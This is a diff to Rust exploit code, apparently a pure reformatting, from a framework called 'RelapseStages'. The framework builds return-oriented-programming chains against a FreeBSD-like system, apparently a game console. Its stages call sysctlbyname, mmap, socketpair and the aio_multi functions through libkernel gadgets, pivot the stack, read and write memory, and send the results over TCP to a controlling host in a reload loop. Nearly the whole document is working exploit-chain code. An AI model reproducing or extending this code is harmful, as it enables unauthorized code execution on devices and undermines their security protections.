-            r.pop_rdi(0); r.pop_rdx(0); r.pop_rsi(0);
+            r.pop_rdi(0);
+            r.pop_rdx(0);
+            r.pop_rsi(0);
             let va_slot = r.pos() + 8;
             r.pop_rcx(0);
             r.call_lk(self.fw.lk.sysctlbyname);
@@ -866,7 +1114,9 @@ impl RelapseStages {
             r.align();
             r.set_r8(4);
             let nb_slot = r.pos() + 8;
-            r.pop_rdi(0); r.pop_rdx(0); r.pop_rsi(0);
+            r.pop_rdi(0);
+            r.pop_rdx(0);
+            r.pop_rsi(0);
             let vw_slot = r.pos() + 8;
             r.pop_rcx(0);
             r.call_lk(self.fw.lk.sysctlbyname);
@@ -875,11 +1125,17 @@ impl RelapseStages {
         }
 
         r.pop_rax(1);
-        r.pop_rdi(s + 0x1F20); r.store();
+        r.pop_rdi(s + 0x1F20);
+        r.store();
         let buf_slot = r.tcp_send(1);
         r.set(buf_slot, s + 0x1F20);
         r.sleep(5000);
-        r.reload_loop(self.reload_dest(), self.reload_size, Some(self.conn_fd_loc), None);
+        r.reload_loop(
+            self.reload_dest(),
+            self.reload_size,
+            Some(self.conn_fd_loc),
+            None,
+        );
 
         let name_a_off = r.place(b"kern.smp.cpus\0");
         let name_b_off = r.place(b"kern.smp.maxcpus\0");
@@ -903,17 +1159,25 @@ impl RelapseStages {
         r.align();
         r.set_r8(4);
         let nc_slot = r.pos() + 8;
-        r.pop_rdi(0); r.pop_rdx(0); r.pop_rsi(0);
+        r.pop_rdi(0);
+        r.pop_rdx(0);
+        r.pop_rsi(0);
         let vc_slot = r.pos() + 8;
         r.pop_rcx(0);
         r.call_lk(self.fw.lk.sysctlbyname);
 
         r.pop_rax(1);
-        r.pop_rdi(s + 0x1F20); r.store();
+        r.pop_rdi(s + 0x1F20);
+        r.store();
         let buf_slot = r.tcp_send(1);
         r.set(buf_slot, s + 0x1F20);
         r.sleep(5000);
-        r.reload_loop(self.reload_dest(), self.reload_size, Some(self.conn_fd_loc), None);
+        r.reload_loop(
+            self.reload_dest(),
+            self.reload_size,
+            Some(self.conn_fd_loc),
+            None,
+        );
 
         let name_c_off = r.place(b"p1003_1b.priority_scheduling\0");
         let val_off = r.place(&value.to_le_bytes());
@@ -934,7 +1198,8 @@ impl RelapseStages {
         let clean_syscall = self.lk + self.fw.lk.clean_syscall;
 
         r.pop_rax(0);
-        r.pop_rdi(name_buf); r.store();
+        r.pop_rdi(name_buf);
+        r.store();
 
         r.align();
         r.pop_rax(0x215);
@@ -943,11 +1208,17 @@ impl RelapseStages {
         r.pop_rsi(size);
         r.pop_rcx(0);
         r.qw(clean_syscall);
-        r.pop_rdi(result); r.store();
+        r.pop_rdi(result);
+        r.store();
 
         let buf_slot = r.tcp_send(8);
         r.set(buf_slot, result);
-        r.reload_loop(self.reload_dest(), self.reload_size, Some(self.conn_fd_loc), None);
+        r.reload_loop(
+            self.reload_dest(),
+            self.reload_size,
+            Some(self.conn_fd_loc),
+            None,
+        );
         r.build(false)
     }
 
@@ -965,16 +1236,25 @@ impl RelapseStages {
         r.pop_rsi(size);
         r.pop_rcx(flags);
         r.call_lk(self.fw.lk.mmap);
-        r.pop_rdi(result); r.store();
+        r.pop_rdi(result);
+        r.store();
 
         let buf_slot = r.tcp_send(8);
         r.set(buf_slot, result);
-        r.reload_loop(self.reload_dest(), self.reload_size, Some(self.conn_fd_loc), None);
+        r.reload_loop(
+            self.reload_dest(),
+            self.reload_size,
+            Some(self.conn_fd_loc),
+            None,
+        );
         r.build(false)
     }
 
     pub fn stage_recv_into(&self, dest_addr: u64, size: u64) -> Vec<u8> {
-        info!(dest = format_args!("0x{dest_addr:x}"), size, "Stage: recv_into");
+        info!(
+            dest = format_args!("0x{dest_addr:x}"),
+            size, "Stage: recv_into"
+        );
         let mut r = self.new_rop();
         self.diag_marker(&mut r, b"S:RECV_I");
         let s = self.scratch;
@@ -996,12 +1276,18 @@ impl RelapseStages {
         r.pop_rsi(dest_addr);
         r.pop_rcx(0x40); // MSG_WAITALL
         r.qw(clean_syscall);
-        r.pop_rdi(s + 0x1F20); r.store();
+        r.pop_rdi(s + 0x1F20);
+        r.store();
         r.set(mcpy_dst, r.addr(recv_fd));
 
         let buf_slot = r.tcp_send(4);
         r.set(buf_slot, s + 0x1F20);
-        r.reload_loop(self.reload_dest(), self.reload_size, Some(self.conn_fd_loc), None);
+        r.reload_loop(
+            self.reload_dest(),
+            self.reload_size,
+            Some(self.conn_fd_loc),
+            None,
+        );
         r.build(false)
     }
 
@@ -1023,26 +1309,37 @@ impl RelapseStages {
         let result_addr = s + 0x1F00;
         let pivot_fwd = s + 0x1C00;
         let pivot_ret = s + 0x1C40;
-        let nst_raw = if stack_top != 0 { stack_top - 0x100 } else { s + 0x1B00 };
+        let nst_raw = if stack_top != 0 {
+            stack_top - 0x100
+        } else {
+            s + 0x1B00
+        };
         let nst = (nst_raw & !0xF) | 8;
 
         r.pop_rax(args_addr);
-        r.pop_rdi(nst + 0x00); r.store();
+        r.pop_rdi(nst + 0x00);
+        r.store();
         r.pop_rax(entry);
-        r.pop_rdi(nst + 0x08); r.store();
+        r.pop_rdi(nst + 0x08);
+        r.store();
         r.pop_rax(lc_pop_rdi);
-        r.pop_rdi(nst + 0x10); r.store();
+        r.pop_rdi(nst + 0x10);
+        r.store();
         r.pop_rax(pivot_ret);
-        r.pop_rdi(nst + 0x18); r.store();
+        r.pop_rdi(nst + 0x18);
+        r.store();
         r.pop_rax(lc_pivot);
-        r.pop_rdi(nst + 0x20); r.store();
+        r.pop_rdi(nst + 0x20);
+        r.store();
 
         r.pop_rax(nst);
-        r.pop_rdi(pivot_fwd + 0x38); r.store();
+        r.pop_rdi(pivot_fwd + 0x38);
+        r.store();
 
         let cont_slot = r.pos() + 8;
         r.pop_rax(0);
-        r.pop_rdi(pivot_ret + 0x38); r.store();
+        r.pop_rdi(pivot_ret + 0x38);
+        r.store();
 
         r.align();
         r.pop_rdi(pivot_fwd);
@@ -1054,7 +1351,12 @@ impl RelapseStages {
 
         let buf_slot = r.tcp_send(result_size);
         r.set(buf_slot, args_addr + result_offset);
-        r.reload_loop(self.reload_dest(), self.reload_size, Some(self.conn_fd_loc), None);
+        r.reload_loop(
+            self.reload_dest(),
+            self.reload_size,
+            Some(self.conn_fd_loc),
+            None,
+        );
 
         r.set(cont_slot, r.addr(chain_cont));
         r.build(false)
@@ -1073,14 +1375,16 @@ impl RelapseStages {
         r.call_n(self.fw.sn.sendnotif);
 
         r.pop_rax(0x444F4E45); // 'DONE'
-        r.pop_rdi(s + 0x1F00); r.store();
+        r.pop_rdi(s + 0x1F00);
+        r.store();
         let buf_slot = r.tcp_send(4);
         r.set(buf_slot, s + 0x1F00);
 
         r.pop_rdi(self.conn_fd_loc);
         r.qw(load);
         let close_slot = r.pos() + 8;
-        r.pop_rdi(0); r.store();
+        r.pop_rdi(0);
+        r.store();
         r.align();
         r.set(close_slot, r.addr(r.pos() + 8));
         r.pop_rdi(0);
@@ -1110,25 +1414,32 @@ impl RelapseStages {
 
         r.nop();
         let diag_msg_slot = r.pos() + 8;
-        r.pop_rdi(0); r.call_n(self.fw.sn.sendnotif);
+        r.pop_rdi(0);
+        r.call_n(self.fw.sn.sendnotif);
 
         match test_name {
             "ping" => {
                 r.pop_rax(0xDEAD0001);
-                r.pop_rdi(result_buf); r.store();
+                r.pop_rdi(result_buf);
+                r.store();
                 r.pop_rax(0xCAFE0001);
-                r.pop_rdi(result_buf + 4); r.store();
+                r.pop_rdi(result_buf + 4);
+                r.store();
             }
             "socketpair" => {
                 let pair_addr = s + 0x100;
                 r.align();
-                r.pop_rdi(AF_UNIX as u64); r.pop_rdx(0);
-                r.pop_rsi(SOCK_STREAM as u64); r.pop_rcx(pair_addr);
+                r.pop_rdi(AF_UNIX as u64);
+                r.pop_rdx(0);
+                r.pop_rsi(SOCK_STREAM as u64);
+                r.pop_rcx(pair_addr);
                 r.call_lk(self.fw.lk.socketpair);
-                r.pop_rdi(result_buf); r.store();
+                r.pop_rdi(result_buf);
+                r.store();
                 r.pop_rdi(pair_addr);
                 r.qw(load);
-                r.pop_rdi(result_buf + 4); r.store();
+                r.pop_rdi(result_buf + 4);
+                r.store();
             }
             "aio_submit" => {
                 let pair_addr = s + 0x100;
@@ -1136,28 +1447,39 @@ impl RelapseStages {
                 let sink_buf = s + 0x300;
                 let id_out = s + 0x400;
                 r.align();
-                r.pop_rdi(AF_UNIX as u64); r.pop_rdx(0);
-                r.pop_rsi(SOCK_STREAM as u64); r.pop_rcx(pair_addr);
+                r.pop_rdi(AF_UNIX as u64);
+                r.pop_rdx(0);
+                r.pop_rsi(SOCK_STREAM as u64);
+                r.pop_rcx(pair_addr);
                 r.call_lk(self.fw.lk.socketpair);
                 r.pop_rax(0);
-                r.pop_rdi(req_buf); r.store();
+                r.pop_rdi(req_buf);
+                r.store();
                 r.pop_rax(1);
-                r.pop_rdi(req_buf + 0x08); r.store();
+                r.pop_rdi(req_buf + 0x08);
+                r.store();
                 r.pop_rax(sink_buf);
-                r.pop_rdi(req_buf + 0x10); r.store();
+                r.pop_rdi(req_buf + 0x10);
+                r.store();
                 r.pop_rax(0);
-                r.pop_rdi(req_buf + 0x18); r.store();
+                r.pop_rdi(req_buf + 0x18);
+                r.store();
                 r.pop_rdi(pair_addr);
                 r.qw(load);
-                r.pop_rdi(req_buf + 0x20); r.store();
+                r.pop_rdi(req_buf + 0x20);
+                r.store();
                 r.align();
-                r.pop_rdi(req_buf); r.pop_rdx(3);
-                r.pop_rsi(1); r.pop_rcx(id_out);
+                r.pop_rdi(req_buf);
+                r.pop_rdx(3);
+                r.pop_rsi(1);
+                r.pop_rcx(id_out);
                 r.call_lk(self.fw.lk.aio_submit_read);
-                r.pop_rdi(result_buf); r.store();
+                r.pop_rdi(result_buf);
+                r.store();
                 r.pop_rdi(id_out);
                 r.qw(load);
-                r.pop_rdi(result_buf + 4); r.store();
+                r.pop_rdi(result_buf + 4);
+                r.store();
             }
             "aio_poll" => {
                 let pair_addr = s + 0x100;
@@ -1166,35 +1488,47 @@ impl RelapseStages {
                 let id_out = s + 0x400;
                 let states_buf_local = s + 0x410;
                 r.align();
-                r.pop_rdi(AF_UNIX as u64); r.pop_rdx(0);
-                r.pop_rsi(SOCK_STREAM as u64); r.pop_rcx(pair_addr);
+                r.pop_rdi(AF_UNIX as u64);
+                r.pop_rdx(0);
+                r.pop_rsi(SOCK_STREAM as u64);
+                r.pop_rcx(pair_addr);
                 r.call_lk(self.fw.lk.socketpair);
                 r.pop_rax(0);
-                r.pop_rdi(req_buf); r.store();
+                r.pop_rdi(req_buf);
+                r.store();
                 r.pop_rax(1);
-                r.pop_rdi(req_buf + 0x08); r.store();
+                r.pop_rdi(req_buf + 0x08);
+                r.store();
                 r.pop_rax(sink_buf);
-                r.pop_rdi(req_buf + 0x10); r.store();
+                r.pop_rdi(req_buf + 0x10);
+                r.store();
                 r.pop_rax(0);
-                r.pop_rdi(req_buf + 0x18); r.store();
+                r.pop_rdi(req_buf + 0x18);
+                r.store();
                 r.pop_rdi(pair_addr);
                 r.qw(load);
-                r.pop_rdi(req_buf + 0x20); r.store();
+                r.pop_rdi(req_buf + 0x20);
+                r.store();
                 r.align();
-                r.pop_rdi(req_buf); r.pop_rdx(3);
-                r.pop_rsi(1); r.pop_rcx(id_out);
+                r.pop_rdi(req_buf);
+                r.pop_rdx(3);
+                r.pop_rsi(1);
+                r.pop_rcx(id_out);
                 r.call_lk(self.fw.lk.aio_submit_read);
                 r.sleep(200000);
                 r.align();
-                r.pop_rdi(id_out); r.pop_rdx(states_buf_local);
+                r.pop_rdi(id_out);
+                r.pop_rdx(states_buf_local);
                 r.pop_rsi(1);
                 r.call_lk(self.fw.lk.aio_multi_poll.unwrap());
                 r.pop_rdi(states_buf_local);
                 r.qw(load);
-                r.pop_rdi(result_buf); r.store();
+                r.pop_rdi(result_buf);
+                r.store();
                 r.pop_rdi(id_out);
                 r.qw(load);
-                r.pop_rdi(result_buf + 4); r.store();
+                r.pop_rdi(result_buf + 4);
+                r.store();
             }
             "setup_mini" => {
                 let n = 2usize;
@@ -1209,34 +1543,46 @@ impl RelapseStages {
                 }
                 r.sleep(200000);
                 r.align();
-                r.pop_rdi(s + 0x400); r.pop_rdx(s + 0x410);
+                r.pop_rdi(s + 0x400);
+                r.pop_rdx(s + 0x410);
                 r.pop_rsi(n as u64);
                 r.call_lk(self.fw.lk.aio_multi_poll.unwrap());
                 r.pop_rdi(s + 0x410);
                 r.qw(load);
-                r.pop_rdi(result_buf); r.store();
+                r.pop_rdi(result_buf);
+                r.store();
                 r.pop_rdi(s + 0x400);
                 r.qw(load);
-                r.pop_rdi(result_buf + 4); r.store();
+                r.pop_rdi(result_buf + 4);
+                r.store();
             }
             "getpid" => {
                 r.call_lk(self.fw.lk.getpid);
-                r.pop_rdi(result_buf + 4); r.store();
+                r.pop_rdi(result_buf + 4);
+                r.store();
                 r.pop_rax(0);
-                r.pop_rdi(result_buf); r.store();
+                r.pop_rdi(result_buf);
+                r.store();
             }
             _ => {
                 r.pop_rax(0xBAD00000);
-                r.pop_rdi(result_buf); r.store();
+                r.pop_rdi(result_buf);
+                r.store();
                 r.pop_rax(0);
-                r.pop_rdi(result_buf + 4); r.store();
+                r.pop_rdi(result_buf + 4);
+                r.store();
             }
         }
 
         let buf_slot = r.tcp_send(8);
         r.set(buf_slot, result_buf);
         r.sleep(100000);
-        r.reload_loop(self.reload_dest(), self.reload_size, Some(self.conn_fd_loc), None);
+        r.reload_loop(
+            self.reload_dest(),
+            self.reload_size,
+            Some(self.conn_fd_loc),
+            None,
+        );
         let diag_msg_off = r.place(&format!("DIAG:{test_name}\0").into_bytes());
         r.set(diag_msg_slot, r.addr(diag_msg_off));
         r.build(false)
@@ -1254,19 +1600,29 @@ impl RelapseStages {
         for i in 0..count {
             let gid = u32::from_le_bytes(ids_data[i * 4..(i + 1) * 4].try_into().unwrap());
             r.pop_rax(gid as u64);
-            r.pop_rdi(ids_addr + (i * 4) as u64); r.store();
+            r.pop_rdi(ids_addr + (i * 4) as u64);
+            r.store();
         }
 
         r.align();
-        r.pop_rdi(ids_addr); r.pop_rdx(states_buf); r.pop_rsi(count as u64);
+        r.pop_rdi(ids_addr);
+        r.pop_rdx(states_buf);
+        r.pop_rsi(count as u64);
         r.call_lk(self.fw.lk.aio_multi_cancel.unwrap());
-        r.pop_rdi(result); r.store();
+        r.pop_rdi(result);
+        r.store();
         r.pop_rax(0);
-        r.pop_rdi(result + 4); r.store();
+        r.pop_rdi(result + 4);
+        r.store();
 
         let buf_slot = r.tcp_send(8);
         r.set(buf_slot, result);
-        r.reload_loop(self.reload_dest(), self.reload_size, Some(self.conn_fd_loc), None);
+        r.reload_loop(
+            self.reload_dest(),
+            self.reload_size,
+            Some(self.conn_fd_loc),
+            None,
+        );
         r.build(false)
     }
 
@@ -1284,10 +1640,16 @@ impl RelapseStages {
         }
 
         r.pop_rax(fds.len() as u64);
-        r.pop_rdi(result); r.store();
+        r.pop_rdi(result);
+        r.store();
         let buf_slot = r.tcp_send(4);
         r.set(buf_slot, result);
-        r.reload_loop(self.reload_dest(), self.reload_size, Some(self.conn_fd_loc), None);
+        r.reload_loop(
+            self.reload_dest(),
+            self.reload_size,
+            Some(self.conn_fd_loc),
+            None,
+        );
         r.build(false)
     }
 }
